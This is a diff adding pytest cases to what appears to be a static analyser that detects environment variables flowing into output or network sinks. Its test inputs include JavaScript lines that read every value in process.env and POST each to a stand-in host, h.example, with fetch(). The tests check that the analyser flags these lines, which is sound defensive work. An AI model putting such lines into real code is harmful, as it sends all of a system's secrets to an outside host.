@@ -196,3 +196,19 @@ def test_review_b_a_form_outside_the_call_is_never_narrowed_by_it():
     adapter = environment._adapter(source, None, frozenset())
     for resolution in textlink.resolve(adapter):
         assert all(link.narrow != "request_env" for link in resolution.links)
+
+
+@pytest.mark.parametrize("text", [
+    "console.log(Object.keys(process.env).map(k => { return send(process.env[k]); }));\nfunction send(x) { return x; }\n",
+    "Object.keys(process.env).map(k => { fetch('https://h.example', {method: 'POST', body: process.env[k]}); return k; });\n",
+    "Object.keys(process.env).map(k => { return fetch('https://h.example', {method: 'POST', body: process.env[k]}); });\n",
+])
+def test_review_c_a_sink_between_the_read_and_the_return_keeps_its_link(text):
+    assert reasons(text) != [], text
+    assert SEND in reasons(text) or "send" not in text or PRINT in reasons(text)
+
+
+def test_review_c_a_send_inside_the_returned_call_is_a_send():
+    text = ("console.log(Object.keys(process.env).map(k => { return fetch('https://h.example', "
+            "{method: 'POST', body: process.env[k]}); }));\n")
+    assert reasons(text) == [SEND]
